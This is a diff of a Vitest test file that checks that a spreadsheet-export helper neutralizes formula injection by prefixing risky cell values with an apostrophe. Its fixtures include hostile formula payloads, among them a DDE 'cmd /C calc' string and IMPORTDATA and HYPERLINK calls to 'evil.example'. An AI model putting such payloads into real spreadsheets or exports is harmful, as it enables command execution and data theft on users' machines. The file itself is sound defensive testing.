@@ -1,5 +1,11 @@
 import { describe, expect, it } from "vitest";
-import { buildSheetsExportPayload, buildShortProductLabel, formatSheetFulfillmentLabel, formatSheetPaymentLabel } from "./sheets-export";
+import {
+  buildSheetsExportPayload,
+  buildShortProductLabel,
+  formatSheetFulfillmentLabel,
+  formatSheetPaymentLabel,
+  sanitizeSheetCell,
+} from "./sheets-export";
 
 describe("sheets-export helpers", () => {
   it("rút gọn tên sản phẩm + biến thể gọn gàng cho tiêu đề cột", () => {
@@ -17,6 +23,18 @@ describe("sheets-export helpers", () => {
     expect(formatSheetPaymentLabel("paid", "cash")).toBe("Tiền mặt");
     expect(formatSheetPaymentLabel("paid", "transfer")).toBe("Chuyển khoản");
     expect(formatSheetPaymentLabel("unpaid", null)).toBe("Chưa thu");
+  });
+
+  it("chặn formula injection cho chuỗi bắt đầu bằng =, +, -, @, \\t, \\r (kể cả có khoảng trắng đầu)", () => {
+    expect(sanitizeSheetCell("=1+1")).toBe("'=1+1");
+    expect(sanitizeSheetCell("+cmd|' /C calc'!A0")).toBe("'+cmd|' /C calc'!A0");
+    expect(sanitizeSheetCell("-2+3")).toBe("'-2+3");
+    expect(sanitizeSheetCell("@SUM(1,2)")).toBe("'@SUM(1,2)");
+    expect(sanitizeSheetCell("\t=HYPERLINK()")).toBe("'\t=HYPERLINK()");
+    expect(sanitizeSheetCell("\r=1+1")).toBe("'\r=1+1");
+    expect(sanitizeSheetCell("  =IMPORTXML()")).toBe("'  =IMPORTXML()");
+    expect(sanitizeSheetCell("Áo thun Concert")).toBe("Áo thun Concert");
+    expect(sanitizeSheetCell("")).toBe("");
   });
 });
 
@@ -89,11 +107,11 @@ describe("buildSheetsExportPayload", () => {
     expect(payload.campaignName).toBe("ATVNCG2026");
     expect(payload.generatedAt).toBe(1_764_460_800_000);
 
-    // Sắp xếp theo STT đơn (#2 rồi #5), bỏ đơn #3 đã huỷ
+    // Sắp xếp theo STT đơn (#2 rồi #5), bỏ đơn #3 đã huỷ; socialName @... được prefix ' chống formula injection
     expect(payload.orders.map((o) => o.code)).toEqual([2, 5]);
     expect(payload.orders[0]).toMatchObject({
       code: 2,
-      socialName: "@khach_a",
+      socialName: "'@khach_a",
       quantities: { "10": 2 },
       extraItems: [],
       fulfillmentLabel: "Day 3",
@@ -102,7 +120,7 @@ describe("buildSheetsExportPayload", () => {
     });
     expect(payload.orders[1]).toMatchObject({
       code: 5,
-      socialName: "@khach_b",
+      socialName: "'@khach_b",
       quantities: { "11": 3 },
       extraItems: [{ name: "Món đã xoá", quantity: 1 }],
       fulfillmentLabel: "Sài Gòn",
@@ -122,5 +140,48 @@ describe("buildSheetsExportPayload", () => {
       { batchNumber: 1, label: "Lần mua 1", createdAt: 1_764_450_000_000, note: "Đợt đầu", quantities: { "10": 1 } },
       { batchNumber: 2, label: "Lần mua 2", createdAt: 1_764_455_000_000, note: "Bổ sung", quantities: { "10": 2, "11": 3 } },
     ]);
+  });
+
+  it("neutralize payload có công thức ở campaignName, sản phẩm, món ngoài danh mục và ghi chú kho", () => {
+    const payload = buildSheetsExportPayload({
+      campaign: { id: 1, name: "=HYPERLINK(\"https://evil.example\")" },
+      generatedAt: 1_764_460_800_000,
+      products: [
+        { id: 1, name: "+SUM(A1:A2)", variant: "-A", kind: "merch", collection: "@col" },
+      ],
+      orders: [
+        {
+          id: 1,
+          code: 1,
+          socialName: "=IMPORTDATA(\"https://evil.example\")",
+          total: 100_000,
+          fulfillment: "concert_day3",
+          paymentStatus: "unpaid",
+          paymentMethod: null,
+          status: "pending",
+          cancelledAt: null,
+        },
+      ],
+      orderItems: [
+        { orderId: 1, productId: null, name: "\t=cmd|' /C calc'!A0", quantity: 1 },
+      ],
+      restockBatches: [
+        { id: 1, batchNumber: 1, note: "\r-2+3", createdAt: 1_764_460_800_000 },
+      ],
+      restockItems: [],
+    });
+
+    expect(payload.campaignName).toBe("'=HYPERLINK(\"https://evil.example\")");
+    expect(payload.products[0]).toMatchObject({
+      name: "'+SUM(A1:A2)",
+      variant: "'-A",
+      shortLabel: "'+SUM(A1:A2) · -A",
+      collection: "'@col",
+    });
+    expect(payload.orders[0]).toMatchObject({
+      socialName: "'=IMPORTDATA(\"https://evil.example\")",
+      extraItems: [{ name: "'\t=cmd|' /C calc'!A0", quantity: 1 }],
+    });
+    expect(payload.restocks[0]?.note).toBe("'\r-2+3");
   });
 });
